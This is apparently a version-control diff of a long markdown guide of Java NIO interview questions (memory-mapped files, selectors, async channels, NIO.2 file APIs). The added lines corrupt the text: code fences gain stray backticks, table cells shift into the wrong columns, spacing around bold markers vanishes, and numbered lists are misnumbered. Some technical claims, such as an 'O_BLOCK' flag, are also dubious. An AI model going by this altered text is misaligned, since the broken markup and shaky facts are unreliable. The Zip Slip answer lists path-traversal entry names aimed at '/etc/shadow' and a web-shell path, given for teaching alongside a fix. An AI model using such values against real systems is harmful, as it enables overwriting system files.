@@ -1067,7 +1069,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q56: How do you implement a High-Throughput Chunked File Upload using `FileChannel`?
 - **What the Interviewer Evaluates:** Position-independent I/O, multi-threaded parallelism, and chunked assembly.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class ConcurrentFileUploader {
       public void writeChunk(FileChannel channel, long chunkOffset, byte[] chunkData) throws IOException {
           ByteBuffer buffer = ByteBuffer.wrap(chunkData);
@@ -1090,7 +1092,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - `channel.position()` queries or sets the channel's current internal file pointer.
   - **The Race Hazard:**
-    ```java
+    ```java`
     // Thread 1:
     channel.position(100);
     channel.write(buf1);
@@ -1112,7 +1114,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** NIO in-memory pipes, unidirectional channels, and selector integration.
 - **Standout Technical Answer:**
   - `java.nio.channels.Pipe` is an in-memory unidirectional channel pair:
-    ```java
+    ```java`
     Pipe pipe = Pipe.open();
     Pipe.SinkChannel sink = pipe.sink();     // Writable end
     Pipe.SourceChannel source = pipe.source(); // Readable end
@@ -1165,7 +1167,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Virtual memory architecture, demand paging, kernel bypass, and `MappedByteBuffer`.
 - **Standout Technical Answer:**
   - `fileChannel.map(MapMode mode, long position, long size)` invokes the native OS **`mmap()` system call**:
-    ```java
+    ```java`
     MappedByteBuffer mmap = channel.map(FileChannel.MapMode.READ_WRITE, 0, 1024 * 1024 * 1024); // 1GB
     ```
   - **Under the Hood:**
@@ -1183,11 +1185,11 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q62: What are the differences between `MapMode.READ_ONLY`, `READ_WRITE`, and `PRIVATE`?
 - **What the Interviewer Evaluates:** Memory protection flags, Copy-On-Write (COW) semantics, and process isolation.
 - **Standout Technical Answer:**
-  | Map Mode | Native OS Flag | Read Behavior | Write Behavior | Disk Persistence |
-  | :--- | :--- | :--- | :--- | :--- |
-  | **`READ_ONLY`** | `PROT_READ`, `MAP_SHARED` | Normal | Throws `ReadOnlyBufferException` | None |
-  | **`READ_WRITE`** | `PROT_READ \| PROT_WRITE`, `MAP_SHARED` | Normal | Modifies shared memory | **Flushed to disk**; visible to all processes |
-  | **`PRIVATE`** | `PROT_READ \| PROT_WRITE`, `MAP_PRIVATE` | Normal | **Copy-On-Write (COW)** | **NEVER FLUSHED TO DISK** |
+| Map Mode         | Native OS Flag            | Read Behavior               | Write Behavior                   | Disk Persistence        | -                                             | -   |
+| :--------------- | :------------------------ | :-------------------------- | :------------------------------- | :---------------------- | --------------------------------------------- | --- |
+| **`READ_ONLY`**  | `PROT_READ`, `MAP_SHARED` | Normal                      | Throws `ReadOnlyBufferException` | None                    | -                                             | -   |
+| **`READ_WRITE`**| `PROT_READ \``            | PROT_WRITE`, `MAP_SHARED``  | Normal                           | Modifies shared memory  |**Flushed to disk**; visible to all processes | ``  |
+| **`PRIVATE`**| `PROT_READ \``            | PROT_WRITE`, `MAP_PRIVATE`` | Normal                           |**Copy-On-Write (COW)**|**NEVER FLUSHED TO DISK**                     | ``  |
   - **`MapMode.PRIVATE` Deep Dive:**
     - Any write to the buffer triggers the OS to create a private physical RAM copy of that specific 4KB page.
     - Modifications are visible **ONLY to the calling JVM process**.
@@ -1237,7 +1239,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - `FileChannel.map(mode, position, size)` accepts a `long size`, **BUT `MappedByteBuffer` inherits from `ByteBuffer`, whose `capacity` is a 32-bit signed `int` (capped at $2\text{ GB} - 1$)**!
   - Attempting `channel.map(mode, 0, 5_000_000_000L)` throws **`IllegalArgumentException: Size exceeds Integer.MAX_VALUE`**!
   - **The Solution: Multi-Buffer Segmentation (Slotted Mapping):**
-    ```java
+    ```java`
     public class HugeMappedFile {
         private static final long CHUNK_SIZE = 1L << 30; // 1 GB chunks
         private final MappedByteBuffer[] chunks;
@@ -1268,11 +1270,11 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Low-level OS memory paging, external file truncation, and fatal JVM process crashes.
 - **Standout Technical Answer:**
   - Suppose Process A maps a 100MB file:
-    ```java
+    ```java`
     MappedByteBuffer mmap = channel.map(MapMode.READ_WRITE, 0, 100 * 1024 * 1024);
     ```
   - While Process A is running, an external admin or script truncates the file to 10MB:
-    ```bash
+    ```bash`
     truncate -s 10M file.dat
     ```
   - **The Fatal Crash Sequence:**
@@ -1342,7 +1344,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     2. The page table mappings become invalid.
     3. The CPU core making the change must invalidate that page translation in its own local TLB.
     4. **However, other CPU cores may also have cached that translation in their private TLBs!**
-    5. The OS kernel sends an **Inter-Processor Interrupt (IPI)** to **EVERY OTHER CPU CORE** in the server, forcing them to pause execution and flush their TLBs (**TLB Shootdown**)!
+    5. The OS kernel sends an **Inter-Processor Interrupt (IPI)**to**EVERY OTHER CPU CORE** in the server, forcing them to pause execution and flush their TLBs (**TLB Shootdown**)!
     6. On high-core servers (64 to 128 cores), frequent mmap allocations and deallocations cause constant TLB shootdowns, stalling all CPU cores and destroying latency SLAs!
 - **Follow-Up Trap:** *"How do you avoid TLB shootdowns in mmap-heavy architectures?"*
   - *Winning Answer:* "Allocate large, long-lived memory mappings upfront and pool them, completely avoiding frequent mapping and unmapping cycles."
@@ -1352,7 +1354,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q71: How do you build an Ultra-Fast Inter-Process Communication (IPC) Ring Buffer using `MappedByteBuffer`?
 - **What the Interviewer Evaluates:** Cross-process shared memory, lock-free ring buffers, and memory barrier synchronization.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class SharedMemoryRingBuffer {
       private final MappedByteBuffer mmap;
       private static final int HEADER_SIZE = 64; // Reserve 64B cache-line for head/tail pointers
@@ -1395,7 +1397,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **HugePages (2MB or 1GB Pages):**
     - With 2MB HugePages, a 100GB file requires only **51,200 page entries** ($500\text{x fewer entries}$)!
     - Entire page table fits into the CPU TLB cache.
-    - **Throughput Gain:** Memory-mapped random read throughput increases by **$20\%\text{--}40\%$**, with significantly lower latency jitter.
+    - **Throughput Gain:**Memory-mapped random read throughput increases by**$20\%\text{--}40\%$**, with significantly lower latency jitter.
 - **Follow-Up Trap:** *"What is Transparent HugePages (THP) and why does Cassandra/Redis recommend disabling it?"*
   - *Winning Answer:* "THP attempts to defragment memory into 2MB pages dynamically in the background, causing catastrophic 500ms multi-thread pauses during memory compaction; static HugePages are preferred."
 
@@ -1419,7 +1421,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q74: How do you perform atomic compare-and-swap (CAS) operations on memory-mapped files using `VarHandle`?
 - **What the Interviewer Evaluates:** Lock-free shared memory algorithms, Java 9 VarHandle on ByteBuffers, and atomic persistence.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class AtomicMmapCounter {
       private static final VarHandle INT_VIEW = MethodHandles.byteBufferViewVarHandle(int[].class, ByteOrder.nativeOrder());
       private final MappedByteBuffer mmap;
@@ -1447,7 +1449,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - In C/Linux, `madvise(addr, len, advice)` gives the kernel hints about expected access patterns:
     - **`MADV_SEQUENTIAL`:** Tells the kernel reads will be sequential $\to$ Kernel aggressively reads ahead 1MB blocks and frees old pages immediately.
-    - **`MADV_RANDOM`:** Tells the kernel reads are completely random $\to$ **Disables kernel read-ahead**, preventing wasted disk bandwidth loading adjacent blocks!
+    - **`MADV_RANDOM`:**Tells the kernel reads are completely random $\to$**Disables kernel read-ahead**, preventing wasted disk bandwidth loading adjacent blocks!
     - **`MADV_WILLNEED`:** Pre-faults pages into RAM in the background.
   - **In Java:**
     - Standard Java 8–20 has **no native `madvise` API** (only `mmap.load()` which simulates `MADV_WILLNEED`).
@@ -1464,7 +1466,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Allocates a contiguous `new byte[(int) size]` on the **JVM Heap**.
     - If reading a 3GB file:
       - Array size overflows 32-bit int limit ($> 2.14\text{ GB}$).
-      - Even for a 1.5GB file, finding 1.5GB of **contiguous free heap memory** triggers massive GC pauses and typically crashes with **`OutOfMemoryError: Java heap space`**!
+      - Even for a 1.5GB file, finding 1.5GB of **contiguous free heap memory**triggers massive GC pauses and typically crashes with**`OutOfMemoryError: Java heap space`**!
   - `FileChannel.map()`:
     - Allocates **ZERO bytes on the JVM heap**!
     - Maps the 3GB file into 64-bit virtual address space.
@@ -1495,7 +1497,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - **NO, standard Java strictly forbids this for security reasons.**
   - **Operating System Protection (`W^X` Policy):**
-    - Modern OS kernels enforce **Write XOR Execute** (`W^X`): a memory page can be writable, OR executable, but **NEVER BOTH SIMULTANEOUSLY** (prevents buffer overflow exploits).
+    - Modern OS kernels enforce **Write XOR Execute**(`W^X`): a memory page can be writable, OR executable, but**NEVER BOTH SIMULTANEOUSLY** (prevents buffer overflow exploits).
     - `FileChannel.map()` only supports `PROT_READ` and `PROT_WRITE`; it never sets `PROT_EXEC`.
   - In JIT compilation, HotSpot allocates separate executable native code buffers (`CodeCache`) managed through private C++ memory interfaces.
 - **Follow-Up Trap:** *"Can C code execute mmap memory?"*
@@ -1511,7 +1513,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Although the process has plenty of total virtual memory, attempting to map a new 4GB contiguous block fails with:
       `IOException: Map failed: Cannot allocate memory` (error `ENOMEM`)!
     - In addition, kernel `vm_area_struct` data structures grow, exhausting the Linux kernel map limit:
-      ```bash
+      ```bash`
       /proc/sys/vm/max_map_count (default 65530)
       ```
     - Once `max_map_count` is reached, any subsequent `mmap()` call fails immediately!
@@ -1524,7 +1526,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q80: How do you build a Lock-Free Key-Value Store using Memory-Mapped Files?
 - **What the Interviewer Evaluates:** High-performance storage architecture, memory offsets, atomic slot reservation, and persistence.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class MmapKeyValueStore {
       private static final int ENTRY_SIZE = 128; // 32B Key + 96B Value
       private final MappedByteBuffer mmap;
@@ -1567,10 +1569,11 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - Standard Java sockets are created in **Blocking Mode** (`O_BLOCK`).
   - Calling `channel.configureBlocking(false)`:
     1. Executes a native JNI call that invokes the OS system call:
-       - On Linux / Unix: `fcntl(fd, F_SETFL, flags | O_NONBLOCK)`
+| - On Linux / Unix: `fcntl(fd, F_SETFL, flags` | O_NONBLOCK)`` |
+| --------------------------------------------- | ------------- |
        - On Windows: `ioctlsocket(s, FIONBIO, &mode)`
-    2. Modifies the file descriptor in the OS kernel network stack.
-    3. **Behavioral Transformation:**
+    1. Modifies the file descriptor in the OS kernel network stack.
+    2. **Behavioral Transformation:**
        - `channel.read(buf)`: If no data is available in the kernel socket receive buffer, it **DOES NOT BLOCK**. It returns **`0` immediately**!
        - `channel.write(buf)`: If the kernel socket send buffer is full, it **DOES NOT BLOCK**. It writes whatever bytes fit (even $0\text{ bytes}$) and returns immediately.
        - `channel.connect(remote)`: Returns `false` immediately; connection handshake proceeds asynchronously in the background.
@@ -1648,7 +1651,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - As connections grow to 10,000, CPU overhead explodes linearly ($O(N)$), even if only 1 socket has active data!
   - **`epoll()` (Linux) & `kqueue()` (BSD/macOS) ($O(1)$ - Modern Standard):**
     - **Kernel Event Registration:** Descriptors are registered in a kernel Red-Black tree once via `epoll_ctl()`.
-    - **Hardware Interrupt Driven:** When network packets arrive, the NIC driver places the ready descriptor onto an internal **Ready Doubly-Linked List**.
+    - **Hardware Interrupt Driven:**When network packets arrive, the NIC driver places the ready descriptor onto an internal**Ready Doubly-Linked List**.
     - `epoll_wait()` only returns the sockets that are **ACTUALLY READY** ($O(\text{ready\_events})$).
     - Latency remains identical whether monitoring 10 connections or 1,000,000 connections!
 - **Follow-Up Trap:** *"What multiplexer does Java NIO use on Windows?"*
@@ -1699,7 +1702,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - In 99.99% of normal operations, the socket send buffer is **EMPTY** (bytes are immediately transmitted to the network card).
   - **The Bug:**
     - If you register `OP_WRITE` permanently:
-      ```java
+      ```java`
       key.interestOps(SelectionKey.OP_READ | SelectionKey.OP_WRITE);
       ```
     - The kernel sees that the send buffer has space, so **`selector.select()` RETURNS IMMEDIATELY ON EVERY SINGLE ITERATION**!
@@ -1740,7 +1743,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Selector internal set mechanics, duplicate processing bugs, and `NullPointerException` crashes.
 - **Standout Technical Answer:**
   - The standard NIO event loop:
-    ```java
+    ```java`
     Set<SelectionKey> selected = selector.selectedKeys();
     Iterator<SelectionKey> it = selected.iterator();
     while (it.hasNext()) {
@@ -1750,7 +1753,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     }
     ```
   - **Under the Hood:**
-    - The `Selector` **ADDS** ready keys to the `selectedKeys()` set, but **IT NEVER REMOVES THEM**!
+    - The `Selector` **ADDS**ready keys to the `selectedKeys()` set, but**IT NEVER REMOVES THEM**!
     - If you omit `it.remove()`:
       - The key remains in the `selectedKeys` set on the next iteration.
       - On the next loop, you will attempt to process the stale key again, even if no new data arrived!
@@ -1817,12 +1820,12 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Session tracking in event loops, object lifecycles, and memory leak vectors.
 - **Standout Technical Answer:**
   - `key.attach(Object ob)` attaches an arbitrary application object (e.g., `SessionState`, `HttpDecoder`, `ByteBufferQueue`) to the `SelectionKey`:
-    ```java
+    ```java`
     SelectionKey key = channel.register(selector, SelectionKey.OP_READ);
     key.attach(new ClientSession(channel));
     ```
   - Allows event loop threads to retrieve context state instantly during `selectedKeys()` dispatch:
-    ```java
+    ```java`
     ClientSession session = (ClientSession) key.attachment();
     ```
   - **The Memory Leak Hazard:**
@@ -1839,16 +1842,16 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** TCP socket termination states, FIN-ACK teardowns, and port exhaustion.
 - **Standout Technical Answer:**
   - When a Java application closes a socket (`channel.close()`):
-    - Default behavior: The OS closes the socket in the background, entering the **`TIME_WAIT` state** for **$2 \times \text{MSL}$ ($60\text{--}120\text{ seconds}$)** to ensure delayed in-flight packets expire.
+    - Default behavior: The OS closes the socket in the background, entering the **`TIME_WAIT` state**for**$2 \times \text{MSL}$ ($60\text{--}120\text{ seconds}$)** to ensure delayed in-flight packets expire.
   - **The Port Exhaustion Disaster:**
     - In high-throughput microservices opening and closing 10,000 connections/sec:
     - All 65,535 local TCP ephemeral ports become stuck in `TIME_WAIT`!
     - New outgoing connections crash with `Cannot assign requested address` (`EADDRNOTAVAIL`).
   - **`SO_LINGER` Configuration:**
-    ```java
+    ```java`
     channel.setOption(StandardSocketOptions.SO_LINGER, 0);
     ```
-    - **Linger = 0:** Forces an **Abrupt Reset (`RST`)** on close!
+    - **Linger = 0:**Forces an**Abrupt Reset (`RST`)** on close!
     - Completely **BYPASSES `TIME_WAIT`** and frees the port immediately!
   - **Warning:** Any in-flight data that was not yet delivered is permanently discarded.
 - **Follow-Up Trap:** *"Why is `TIME_WAIT` normally desirable in TCP?"*
@@ -1868,7 +1871,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Server receives partial data and holds the ACK waiting to piggyback on a response (**Delayed ACK - 40ms to 200ms timer**)!
     - **Both client and server wait for each other for 40ms**, turning a $500\mu\text{s}$ RPC call into a 40ms stall!
   - **The Mandatory Fix:**
-    ```java
+    ```java`
     channel.setOption(StandardSocketOptions.TCP_NODELAY, true);
     ```
     - Disables Nagle's algorithm. Packets are transmitted to the network card immediately, restoring sub-millisecond RPC latency.
@@ -1885,7 +1888,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - That single thread accepts all connections and distributes them to workers.
     - Becomes a CPU bottleneck on 64-core servers.
   - **`SO_REUSEPORT`:**
-    - Allows **MULTIPLE INDEPENDENT THREADS OR PROCESSES** to bind to the **EXACT SAME IP AND PORT (`8080`)**!
+    - Allows **MULTIPLE INDEPENDENT THREADS OR PROCESSES**to bind to the**EXACT SAME IP AND PORT (`8080`)**!
     - **Kernel-Level Hardware Load Balancing:**
       - When an incoming connection arrives, the Linux kernel hashes the client IP/port and distributes the connection directly to one of the listening sockets.
       - **Zero Lock Contention between threads!**
@@ -1902,11 +1905,11 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - In non-blocking mode, `channel.write(buf)` is **NEVER GUARANTEED TO WRITE ALL REMAINING BYTES**!
   - If the socket buffer only has space for 100 bytes out of 1,000 bytes, `write()` writes 100 bytes and returns `100`.
   - **The Broken Idiom (100% CPU Spin):**
-    ```java
+    ```java`
     while (buf.hasRemaining()) { channel.write(buf); } // DANGEROUS! Spins CPU if buffer full!
     ```
   - **The Production-Grade Non-Blocking Write Queue:**
-    ```java
+    ```java`
     public void send(SocketChannel channel, SelectionKey key, ByteBuffer data) throws IOException {
         channel.write(data);
         if (data.hasRemaining()) {
@@ -1992,14 +1995,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - Every asynchronous operation in NIO.2 (e.g., `AsynchronousSocketChannel.read()`) provides two method overloads:
   1. **The Future-Based Model:**
-     ```java
+     ```java`
      Future<Integer> future = channel.read(buffer);
      // Polling or blocking:
      Integer bytesRead = future.get(); // Blocks calling thread!
      ```
      - Clunky and defeats the purpose of async I/O if you call `future.get()` synchronously.
-  2. **The CompletionHandler-Based Model (Event-Driven):**
-     ```java
+  1. **The CompletionHandler-Based Model (Event-Driven):**
+     ```java`
      channel.read(buffer, attachment, new CompletionHandler<Integer, Attachment>() {
          @Override
          public void completed(Integer bytesRead, Attachment attach) {
@@ -2038,7 +2041,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - If you call `AsynchronousSocketChannel.open()` without passing a group, it uses a **system-wide default thread pool** (unbounded cached thread pool).
     - Under production traffic spikes, it can spawn thousands of threads, triggering OS thread exhaustion (`OutOfMemoryError: unable to create native thread`)!
   - **Production-Grade Custom Group:**
-    ```java
+    ```java`
     ThreadFactory threadFactory = new ThreadFactoryBuilder().setNameFormat("aio-worker-%d").build();
     ExecutorService executor = new ThreadPoolExecutor(
         16, 16, 0L, TimeUnit.MILLISECONDS,
@@ -2056,7 +2059,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Concurrency invariants, memory corruption, and buffer mutation during background DMA transfers.
 - **Standout Technical Answer:**
   - When you invoke:
-    ```java
+    ```java`
     channel.read(buffer, attach, handler);
     ```
   - **The Strict Memory Invariant:**
@@ -2076,7 +2079,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - Unlike `FileChannel`, an `AsynchronousFileChannel` **HAS NO INTERNAL `position` POINTER**!
   - Every read and write method **MANDATES an explicit `long filePosition` argument**:
-    ```java
+    ```java`
     channel.read(dst, filePosition, attachment, handler);
     channel.write(src, filePosition, attachment, handler);
     ```
@@ -2092,7 +2095,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Thread recursion vs iterative dispatch, immediate completion execution, and trampolining.
 - **Standout Technical Answer:**
   - Suppose you read a stream in chunks by recursively registering the same callback:
-    ```java
+    ```java`
     public void readNextChunk() {
         channel.read(buffer, null, new CompletionHandler<Integer, Void>() {
             public void completed(Integer result, Void att) {
@@ -2118,7 +2121,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q108: How do you bridge `AsynchronousSocketChannel` to a `CompletableFuture`?
 - **What the Interviewer Evaluates:** API modernization, converting callback hell into monadic composability, and error handling.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public static CompletableFuture<Integer> readAsync(AsynchronousSocketChannel channel, ByteBuffer buffer) {
       CompletableFuture<Integer> promise = new CompletableFuture<>();
       channel.read(buffer, null, new CompletionHandler<Integer, Void>() {
@@ -2135,7 +2138,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   }
   ```
   - Allows chaining async I/O seamlessly using modern monadic operators:
-    ```java
+    ```java`
     readAsync(channel, buf)
         .thenApply(this::decodeMessage)
         .thenCompose(this::processBusinessLogicAsync);
@@ -2166,7 +2169,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Non-blocking file locks, async locking completion, and preventing file access race conditions.
 - **Standout Technical Answer:**
   - `AsynchronousFileChannel` provides non-blocking, asynchronous file locking:
-    ```java
+    ```java`
     channel.lock(0, Long.MAX_VALUE, false, null, new CompletionHandler<FileLock, Void>() {
         @Override
         public void completed(FileLock lock, Void attachment) {
@@ -2222,7 +2225,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** SLA enforcement, non-blocking timeout handlers, and `InterruptedByTimeoutException`.
 - **Standout Technical Answer:**
   - `AsynchronousSocketChannel` has built-in timeout support:
-    ```java
+    ```java`
     channel.read(buffer, 5, TimeUnit.SECONDS, attachment, new CompletionHandler<Integer, Attachment>() {
         @Override
         public void completed(Integer result, Attachment att) {
@@ -2265,7 +2268,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 ### Q115: How do you implement an Asynchronous Echo Server using `AsynchronousServerSocketChannel`?
 - **What the Interviewer Evaluates:** End-to-end AIO architecture, accept loops, and non-blocking callback chaining.
 - **Standout Technical Answer:**
-  ```java
+  ```java`
   public class AsyncEchoServer {
       public void start(int port) throws IOException {
           AsynchronousServerSocketChannel server = AsynchronousServerSocketChannel.open().bind(new InetSocketAddress(port));
@@ -2314,11 +2317,11 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Cancellation behavior, exception propagation, and buffer state.
 - **Standout Technical Answer:**
   - If Thread A has dispatched an asynchronous write:
-    ```java
+    ```java`
     channel.write(buffer, null, handler);
     ```
   - And Thread B calls:
-    ```java
+    ```java`
     channel.close();
     ```
   - **The Sequence:**
@@ -2335,7 +2338,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Vectorized asynchronous I/O, multi-buffer transfers, and protocol framing.
 - **Standout Technical Answer:**
   - `AsynchronousSocketChannel` supports vectorized operations:
-    ```java
+    ```java`
     channel.read(ByteBuffer[] dsts, int offset, int length, long timeout, TimeUnit unit, A attach, CompletionHandler<Long, A> handler);
     channel.write(ByteBuffer[] srcs, int offset, int length, long timeout, TimeUnit unit, A attach, CompletionHandler<Long, A> handler);
     ```
@@ -2364,7 +2367,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Half-open connections, dead peer detection, and uncancelled buffer allocations.
 - **Standout Technical Answer:**
   - Suppose a server issues an asynchronous read on 50,000 client sockets:
-    ```java
+    ```java`
     channel.read(buffer, session, handler);
     ```
   - If a client pulls its network cable or loses cellular connectivity:
@@ -2388,7 +2391,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     2. **Send Connection Drain Notification:**
        - Send a "GOAWAY" or HTTP/2 close frame to all active client channels, asking clients to reconnect to other cluster nodes.
     3. **Drain In-Flight Requests with Deadline:**
-       ```java
+       ```java`
        group.shutdown(); // Refuses new channels, finishes pending I/O
        if (!group.awaitTermination(30, TimeUnit.SECONDS)) {
            group.shutdownNow(); // Force close stubborn connections
@@ -2406,9 +2409,9 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **Standout Technical Answer:**
   - `java.io.File` was created in Java 1.0 with severe architectural flaws:
     1. **Silent Boolean Failures:** Methods like `file.delete()` or `file.createNewFile()` return `false` on failure without throwing an exception or explaining *why* it failed (Was it access denied? File locked? Non-existent directory?).
-    2. **Inefficient Metadata Querying:** Calling `file.exists()`, `file.isDirectory()`, and `file.length()` triggers **3 separate native OS filesystem calls**!
+    2. **Inefficient Metadata Querying:**Calling `file.exists()`, `file.isDirectory()`, and `file.length()` triggers**3 separate native OS filesystem calls**!
     3. **No Symlink Support:** Cannot handle symbolic links safely, often getting trapped in circular symlink loops.
-    4. **Memory-Draining Directory Listing:** `file.listFiles()` loads **ALL file objects into a single heap array** at once; listing a directory with 500,000 files crashes with `OutOfMemoryError`!
+    4. **Memory-Draining Directory Listing:**`file.listFiles()` loads**ALL file objects into a single heap array** at once; listing a directory with 500,000 files crashes with `OutOfMemoryError`!
   - **`java.nio.file.Path` & `Files` (Java 7+ NIO.2):**
     - `Path` is a programmatic interface decoupled from the physical filesystem.
     - Rich, granular exceptions (`NoSuchFileException`, `AccessDeniedException`).
@@ -2423,7 +2426,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Stream resource management, OS file descriptor limits (`ulimit -n`), and Try-With-Resources.
 - **Standout Technical Answer:**
   - `Files.lines(path)` returns a lazy `Stream<String>` that reads the file line-by-line:
-    ```java
+    ```java`
     // DANGEROUS! OS RESOURCE LEAK!
     Files.lines(path).filter(line -> line.contains("ERROR")).forEach(System.out::println);
     ```
@@ -2434,7 +2437,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - If executed in a high-throughput loop, the process hits Linux `ulimit -n 65536` within minutes:
       `IOException: Too many open files`!
   - **The Mandatory Fix (Try-With-Resources):**
-    ```java
+    ```java`
     try (Stream<String> lines = Files.lines(path)) {
         lines.filter(line -> line.contains("ERROR")).forEach(System.out::println);
     } // Closes the underlying file stream deterministically!
@@ -2451,7 +2454,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Executes an OS `readdir()` and builds an in-memory `File[]` array of all 1,000,000 elements.
     - Allocates tens of megabytes of heap objects, causing massive GC spikes or OOM crashes.
   - **The Modern Scalable Solution (`DirectoryStream` / `Files.list()`):**
-    ```java
+    ```java`
     try (DirectoryStream<Path> stream = Files.newDirectoryStream(dirPath, "*.csv")) {
         for (Path entry : stream) {
             processFile(entry); // Evaluated lazily 1 file at a time!
@@ -2474,7 +2477,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
   - **The Atomic Publish Pattern:**
     1. Write content to a temporary file: `config.tmp`.
     2. Atomically rename the temp file to replace the live file:
-       ```java
+       ```java`
        Files.move(tmpPath, livePath, StandardCopyOption.ATOMIC_MOVE, StandardCopyOption.REPLACE_EXISTING);
        ```
   - **Kernel Mechanics:**
@@ -2493,7 +2496,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Filesystem change notifications, event listening loops, and file watcher lifecycles.
 - **Standout Technical Answer:**
   - `WatchService` provides a native event notification mechanism for filesystem changes:
-    ```java
+    ```java`
     WatchService watchService = FileSystems.getDefault().newWatchService();
     Path dir = Paths.get("/var/data");
     dir.register(watchService, 
@@ -2545,7 +2548,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - Calling `Files.walk(dir, FileVisitOption.FOLLOW_LINKS)` will loop endlessly until throwing:
       **`java.nio.file.FileSystemLoopException`**!
   - **The Safe Implementation:**
-    ```java
+    ```java`
     Files.walkFileTree(startPath, EnumSet.of(FileVisitOption.FOLLOW_LINKS), Integer.MAX_VALUE, new SimpleFileVisitor<Path>() {
         @Override
         public FileVisitResult visitFileFailed(Path file, IOException exc) {
@@ -2566,14 +2569,14 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Syscall optimization, batch metadata retrieval, and cross-platform file attributes.
 - **Standout Technical Answer:**
   - **The Slow Anti-Pattern (4 System Calls):**
-    ```java
+    ```java`
     long size = Files.size(path);             // Syscall 1 (stat)
     FileTime time = Files.getLastModifiedTime(path); // Syscall 2 (stat)
     boolean isDir = Files.isDirectory(path);  // Syscall 3 (stat)
     boolean isReg = Files.isRegularFile(path); // Syscall 4 (stat)
     ```
   - **The High-Performance Single-Syscall Solution:**
-    ```java
+    ```java`
     BasicFileAttributes attrs = Files.readAttributes(path, BasicFileAttributes.class);
     long size = attrs.size();
     FileTime time = attrs.lastModifiedTime();
@@ -2593,7 +2596,7 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
 - **What the Interviewer Evaluates:** Pluggable filesystems, `java.nio.file.spi.FileSystemProvider`, and in-memory archive manipulation.
 - **Standout Technical Answer:**
   - Java NIO.2 allows treating ZIP and JAR archives as **first-class virtual filesystems**:
-    ```java
+    ```java`
     Path zipPath = Paths.get("/tmp/archive.zip");
     try (FileSystem zipFs = FileSystems.newFileSystem(zipPath, Map.of("create", "true"))) {
         Path internalFile = zipFs.getPath("/reports/2026/data.csv");
@@ -2631,12 +2634,12 @@ An exhaustive, battle-tested compilation of **200 production-grade interview sce
     - An attacker creates a malicious ZIP archive containing an entry named:
       `../../../../../../etc/shadow` or `../../../../var/www/shell.jsp`.
     - A naive unzipping loop extracts it using:
-      ```java
+      ```java`
       Path target = targetDir.resolve(entry.getName());
       Files.copy(zipInput, target); // OVERWRITES ARBITRARY SYSTEM FILES!
       ```
   - **The Bulletproof Defense:**
-    ```java
+    ```java`
     Path destinationDir = Paths.get("/var/app/uploads").toRealPath();
     Path targetFile = destinationDir.resolve(entry.getName()).normalize();
